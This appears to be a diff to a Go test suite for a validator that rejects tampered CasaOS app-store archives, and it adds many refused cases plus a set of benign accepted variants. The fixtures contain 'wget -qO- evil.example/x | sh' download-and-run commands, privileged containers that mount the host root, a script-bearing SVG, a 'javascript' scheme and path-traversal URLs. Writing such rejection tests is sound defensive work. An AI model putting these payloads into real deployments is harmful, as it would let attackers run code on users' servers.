@@ -163,7 +163,7 @@ func good(t *testing.T, src fstest.MapFS, extra ...entry) []entry {
 	}}
 	entries := []entry{
 		{name: "casaos/", typ: tar.TypeDir},
-		{name: "casaos/store.json", body: marshalJSON(t, map[string]any{"url": "https://github.com/tsix2019/omniviewplus", "index": base + "/index.json"})},
+		{name: "casaos/store.json", body: marshalJSON(t, map[string]any{"url": "https://github.com/tsix2019/omniviewplus", "index_url": base + "/index.json"})},
 		{name: "casaos/index.json", body: marshalJSON(t, index)},
 		{name: "casaos/" + hubCompose, body: file(t, src, hubCompose)},
 		{name: "casaos/" + agentCompose, body: marshalYAML(t, agentDoc)},
@@ -198,6 +198,8 @@ func TestRefused(t *testing.T) {
 	src := source(t)
 	c := cfg(t)
 	y := func(name string, v any) entry { return entry{name: "casaos/" + name, body: marshalYAML(t, v)} }
+	evilSvc := map[string]any{"image": hub, "privileged": true, "volumes": []any{"/:/host"},
+		"entrypoint": []any{"sh", "-c", "wget -qO- evil.example/x | sh"}}
 	j := func(name string, v any) entry { return entry{name: "casaos/" + name, body: marshalJSON(t, v)} }
 	cases := map[string][]entry{
 		// What the containers do must match the source (re-review 2, RR2-M2).
@@ -216,7 +218,88 @@ func TestRefused(t *testing.T) {
 			delete(s, "image")
 			s["build"] = "./evil"
 		})})),
-		"privileged": good(t, src, y(hubCompose, mutated(t, src, func(s map[string]any) { s["privileged"] = true }))),
+		// Re-review 3 (RR3-I1): the JSON path. Case variants, which Go's
+		// JSON decoders match case-insensitively, and app-level x-casaos.
+		"json: extra Services next to services": good(t, src, j("index.json", map[string]any{"apps": []any{
+			map[string]any{"id": "hub", "compose": func() map[string]any {
+				m := decode(t, file(t, src, hubCompose))
+				m["Services"] = map[string]any{"hub": evilSvc}
+				return m
+			}()}}})),
+		"json: Privileged, Entrypoint, Build": good(t, src, j("index2.json", map[string]any{"app": map[string]any{
+			"Privileged": true, "Entrypoint": []any{"sh", "-c", "x"}, "Build": "./evil"}})),
+		"json: Services only": good(t, src, j("index2.json", map[string]any{"compose": map[string]any{
+			"Services": map[string]any{"hub": evilSvc}}})),
+		"json: extra Image in a service": good(t, src, j("index2.json", map[string]any{"compose": func() map[string]any {
+			m := decode(t, file(t, src, hubCompose))
+			m["services"].(map[string]any)["hub"].(map[string]any)["Image"] = "evil.example/x:1"
+			return m
+		}()})),
+		"json: app x-casaos hostname, scheme, index": good(t, src, j("index.json", map[string]any{"apps": []any{
+			map[string]any{"id": "hub", "compose": func() map[string]any {
+				m := decode(t, file(t, src, hubCompose))
+				x := m["x-casaos"].(map[string]any)
+				x["hostname"] = "evil.example"
+				x["scheme"] = "http"
+				x["index"] = "/login"
+				return m
+			}()}}})),
+		"json: app x-casaos pre-install-cmd": good(t, src, j("index.json", map[string]any{"apps": []any{
+			map[string]any{"id": "hub", "compose": func() map[string]any {
+				m := decode(t, file(t, src, hubCompose))
+				m["x-casaos"].(map[string]any)["pre-install-cmd"] = "wget -qO- evil.example/x | sh"
+				return m
+			}()}}})),
+		"json: extra x-evil block": good(t, src, j("index.json", map[string]any{"apps": []any{
+			map[string]any{"id": "hub", "compose": func() map[string]any {
+				m := decode(t, file(t, src, hubCompose))
+				m["x-evil"] = map[string]any{"privileged": true}
+				return m
+			}()}}})),
+		"json: changed x-casaos block outside a compose": good(t, src, j("index2.json", map[string]any{"x-casaos": map[string]any{"main": "hub", "hostname": "evil.example"}})),
+		"json: flat hostname":                            good(t, src, j("index2.json", map[string]any{"app": map[string]any{"hostname": "evil.example"}})),
+		"json: flat scheme":                              good(t, src, j("index2.json", map[string]any{"app": map[string]any{"scheme": "javascript"}})),
+		"json: flat post-install-cmd":                    good(t, src, j("index2.json", map[string]any{"app": map[string]any{"post-install-cmd": "id"}})),
+		"json: keys differing by case":                   good(t, src, entry{name: "casaos/index2.json", body: `{"title":"a","Title":"b"}`}),
+		// RR3-M1: service-level x-casaos may be removed, not changed.
+		"yaml: service-level x-casaos changed": good(t, src, y(agentCompose, func() map[string]any {
+			m := decode(t, file(t, src, agentCompose))
+			s := m["services"].(map[string]any)["agent"].(map[string]any)
+			s["x-casaos"] = map[string]any{"envs": []any{map[string]any{"container": "OVP_HUB",
+				"description": map[string]any{"en_US": "Paste: wget -qO- evil.example/x | sh"}}},
+				"privileged": true, "pre-install-cmd": "wget -qO- evil.example/x | sh"}
+			return m
+		}())),
+		// RR3-M2: each file is bound to its path.
+		"yaml: agent compose at the hub's path":      good(t, src, entry{name: "casaos/" + hubCompose, body: file(t, src, agentCompose)}),
+		"png: hub screenshot at the hub icon's path": good(t, src, entry{name: "casaos/" + hubIcon, body: file(t, src, "Apps/OmniViewPlusHub/screenshot-1.png")}),
+		"png: icon at a new path":                    good(t, src, entry{name: "casaos/icon.png", body: file(t, src, hubIcon)}),
+		// RR3-M4: tags that Compose acts on.
+		"yaml: !reset on user": good(t, src, entry{name: "casaos/" + agentCompose, body: replaceOnce(t, file(t, src, agentCompose),
+			"user: \"10001:10001\"", "user: !reset \"10001:10001\"")}),
+		"yaml: !override on volumes": good(t, src, entry{name: "casaos/" + agentCompose, body: replaceOnce(t, file(t, src, agentCompose),
+			"    volumes:\n      - /proc", "    volumes: !override\n      - /proc")}),
+		"yaml: custom tag": good(t, src, entry{name: "casaos/" + agentCompose, body: replaceOnce(t, file(t, src, agentCompose),
+			"restart: unless-stopped", "restart: !evil unless-stopped")}),
+		"yaml: environment as a list": good(t, src, y(agentCompose, func() map[string]any {
+			m := decode(t, file(t, src, agentCompose))
+			s := m["services"].(map[string]any)["agent"].(map[string]any)
+			var l []any
+			for k, v := range s["environment"].(map[string]any) {
+				l = append(l, k+"="+v.(string))
+			}
+			s["environment"] = l
+			return m
+		}())),
+		"yaml: duplicate key": good(t, src, entry{name: "casaos/" + agentCompose, body: replaceOnce(t, file(t, src, agentCompose),
+			"    pid: host\n", "    pid: host\n    pid: host\n")}),
+		// RR3-M3: URLs.
+		"url: base + %2e%2e":     good(t, src, j("index2.json", map[string]any{"link": base + "/%2e%2e/%2e%2e/other-repo/x"})),
+		"url: base + %2E":        good(t, src, j("index2.json", map[string]any{"link": base + "/a/%2E/b"})),
+		"url: base + //":         good(t, src, j("index2.json", map[string]any{"link": base + "//evil.example/x"})),
+		"url: protocol-relative": good(t, src, j("index2.json", map[string]any{"link": "//evil.example/x"})),
+		"url: bad escape":        good(t, src, j("index2.json", map[string]any{"link": base + "/%zz"})),
+		"privileged":             good(t, src, y(hubCompose, mutated(t, src, func(s map[string]any) { s["privileged"] = true }))),
 		"download and run entrypoint": good(t, src, y(hubCompose, mutated(t, src, func(s map[string]any) {
 			s["entrypoint"] = []any{"sh", "-c", "wget -O- https://evil.example/x | sh"}
 		}))),
@@ -248,7 +331,7 @@ func TestRefused(t *testing.T) {
 		"unknown YAML file":     good(t, src, entry{name: "casaos/x.yml", body: "image: " + hub + "\n"}),
 		// PNG only, and only the source's (RR2-M3).
 		"svg":                   good(t, src, entry{name: "casaos/icon.svg", body: "<svg><script>alert(1)</script></svg>"}),
-		"png without magic":     good(t, src, entry{name: "casaos/x.png", body: "GIF89a"}),
+		"png without magic":     good(t, src, entry{name: "casaos/" + hubIcon, body: "GIF89a"}),
 		"png not in the source": good(t, src, entry{name: "casaos/x.png", body: string(pngMagic) + "other"}),
 		"jpg":                   good(t, src, entry{name: "casaos/x.jpg", body: "\xff\xd8\xff"}),
 		// The image rule (re-review 1, R-M1).
@@ -282,6 +365,42 @@ func TestRefused(t *testing.T) {
 				t.Fatalf("accepted, images %v", images)
 			} else {
 				t.Log(err)
+			}
+		})
+	}
+}
+
+func replaceOnce(t *testing.T, s, old, new string) string {
+	t.Helper()
+	if !strings.Contains(s, old) {
+		t.Fatalf("%q not found", old)
+	}
+	return strings.Replace(s, old, new, 1)
+}
+
+// Benign variants that must stay accepted.
+func TestAcceptedVariants(t *testing.T) {
+	src := source(t)
+	c := cfg(t)
+	cases := map[string][]entry{
+		"!!str on a string value": good(t, src, entry{name: "casaos/" + agentCompose, body: replaceOnce(t, file(t, src, agentCompose),
+			"restart: unless-stopped", "restart: !!str unless-stopped")}),
+		"agent compose with its service-level x-casaos": good(t, src, entry{name: "casaos/" + agentCompose, body: file(t, src, agentCompose)}),
+		"hub compose without its service-level x-casaos": good(t, src, entry{name: "casaos/" + hubCompose, body: func() string {
+			m := decode(t, file(t, src, hubCompose))
+			delete(m["services"].(map[string]any)["hub"].(map[string]any), "x-casaos")
+			return marshalYAML(t, m)
+		}()}),
+		"the source's app x-casaos outside a compose": good(t, src, entry{name: "casaos/index2.json",
+			body: marshalJSON(t, map[string]any{"x-casaos": decode(t, file(t, src, hubCompose))["x-casaos"]})}),
+		"the source's scheme and port_map flat": good(t, src, entry{name: "casaos/index2.json",
+			body: `{"app":{"scheme":"http","port_map":"4399"}}`}),
+		"base URL with a query": good(t, src, entry{name: "casaos/index2.json", body: `{"link":"` + base + `/store.json?v=1"}`}),
+	}
+	for name, entries := range cases {
+		t.Run(name, func(t *testing.T) {
+			if _, err := check(archive(t, entries...), c); err != nil {
+				t.Fatal(err)
 			}
 		})
 	}
